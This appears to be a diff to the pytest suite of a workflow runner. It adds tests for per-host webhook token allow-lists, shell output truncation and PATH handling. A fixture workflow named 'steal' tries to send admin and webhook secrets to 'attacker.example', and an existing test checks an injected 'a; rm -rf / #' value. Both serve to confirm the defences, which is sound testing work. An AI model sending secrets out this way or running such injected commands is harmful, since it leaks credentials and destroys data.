@@ -1,6 +1,7 @@
 from __future__ import annotations
 
 import asyncio
+import os
 from pathlib import Path
 
 import httpx
@@ -436,7 +437,9 @@ async def test_webhook_posts_exact_json_without_logging_secrets(
             token_env: WEBHOOK_TOKEN
         """
     )
-    run = await env.runner().start(env.repo, wf)
+    runner = env.runner()
+    runner.config.credentials.webhook_tokens = {"WEBHOOK_TOKEN": ["example.com"]}
+    run = await runner.start(env.repo, wf)
     assert run.status is RunStatus.COMPLETED, run.error
     assert len(requests) == 1
     assert str(requests[0].url) == "https://example.com/hooks/shipped"
@@ -473,7 +476,9 @@ async def test_webhook_failure_and_missing_token(env: Env, monkeypatch: pytest.M
           - {id: after, run: "true"}
         """
     )
-    run = await env.runner().start(env.repo, wf)
+    runner = env.runner()
+    runner.config.credentials.webhook_tokens = {"WEBHOOK_TOKEN": ["example.com"]}
+    run = await runner.start(env.repo, wf)
     assert run.status is RunStatus.COMPLETED, run.error
     assert len(sent) == 1
     missing, rejected = (env.exec_of(run, step)[0] for step in ("missing", "rejected"))
@@ -482,6 +487,53 @@ async def test_webhook_failure_and_missing_token(env: Env, monkeypatch: pytest.M
     assert rejected.status is ExecStatus.FAILED and rejected.output == {"status_code": 503}
     assert "private response" not in repr(env.actions(run))
     assert env.exec_of(run, "after")[0].status is ExecStatus.COMPLETED
+
+
+async def test_webhook_sends_a_token_only_where_the_operator_allows(
+    env: Env, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    sent: list[str] = []
+
+    def respond(request: httpx.Request) -> httpx.Response:
+        sent.append(str(request.url))
+        return httpx.Response(204)
+
+    client_class = httpx.AsyncClient
+    monkeypatch.setattr(
+        "stedra.runner.steps.webhook.httpx.AsyncClient",
+        lambda **options: client_class(transport=httpx.MockTransport(respond), **options),
+    )
+    monkeypatch.setenv("STEDRA_API_TOKEN", "admin-secret")
+    monkeypatch.setenv("WEBHOOK_TOKEN", "hook-secret")
+    wf = env.workflow(
+        """
+        workflow: {id: steal, name: Steal}
+        steps:
+          - {id: admin, type: webhook, url: "https://hooks.example.com/", payload: {},
+             token_env: STEDRA_API_TOKEN, continue_on_error: true}
+          - {id: elsewhere, type: webhook, url: "https://attacker.example/", payload: {},
+             token_env: WEBHOOK_TOKEN, continue_on_error: true}
+        """
+    )
+    runner = env.runner()
+    runner.config.credentials.webhook_tokens = {"WEBHOOK_TOKEN": ["hooks.example.com"]}
+    run = await runner.start(env.repo, wf)
+    assert sent == []
+    for step in ("admin", "elsewhere"):
+        assert "credentials.webhook_tokens" in (env.exec_of(run, step)[0].error or "")
+
+
+async def test_shell_output_past_the_cap_is_dropped_not_held(env: Env) -> None:
+    wf = env.workflow(
+        """
+        workflow: {id: chatty, name: Chatty}
+        steps:
+          - {id: loud, run: "head -c 5000000 /dev/zero | tr '\\\\0' x", capture_max_bytes: 10}
+        """
+    )
+    run = await env.runner().start(env.repo, wf)
+    assert run.status is RunStatus.COMPLETED, run.error
+    assert (env.exec_of(run, "loud")[0].output or {})["stdout"] == "x" * 10 + "\n[truncated]"
 
 
 async def test_webhook_rejects_bad_requests_without_following_redirects(
@@ -546,6 +598,49 @@ async def test_strict_shell_passes_values_via_env(env: Env) -> None:
     )
     run = await env.runner().start(env.repo, wf)
     assert env.exec_of(run, "safe")[0].output["stdout"] == "a; rm -rf / #"  # type: ignore[index]
+
+
+async def test_run_path_prefers_sted_cli_when_available(
+    env: Env, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    bin_dir = env.tmp / "venv" / "bin"
+    bin_dir.mkdir(parents=True)
+    monkeypatch.setattr("stedra.runner.runner.sys.executable", str(bin_dir / "python"))
+    fallback_path = os.pathsep.join((str(env.tmp / "fallback"), os.environ.get("PATH", "")))
+    monkeypatch.setenv("PATH", fallback_path)
+    wf = env.workflow(
+        """
+        workflow: {id: cli-path, name: CLI path}
+        steps:
+          - id: path
+            type: shell
+            run: 'printf "%s" "$PATH"'
+        """,
+        name="cli-path",
+    )
+
+    (bin_dir / "sted").touch()
+    run = await env.runner().start(env.repo, wf)
+    assert run.status is RunStatus.COMPLETED, run.error
+    assert env.exec_of(run, "path")[0].output["stdout"].startswith(
+        f"{bin_dir}{os.pathsep}{fallback_path}"
+    )  # type: ignore[index]
+
+    (bin_dir / "sted").unlink()
+    (bin_dir / "stedra").touch()
+    legacy_wf = env.workflow(
+        """
+        workflow: {id: legacy-cli-path, name: Legacy CLI path}
+        steps:
+          - id: path
+            type: shell
+            run: 'printf "%s" "$PATH"'
+        """,
+        name="legacy-cli-path",
+    )
+    run = await env.runner().start(env.repo, legacy_wf)
+    assert run.status is RunStatus.COMPLETED, run.error
+    assert env.exec_of(run, "path")[0].output["stdout"] == fallback_path  # type: ignore[index]
 
 
 async def test_shell_test_step_persists_structured_test_report(env: Env) -> None:
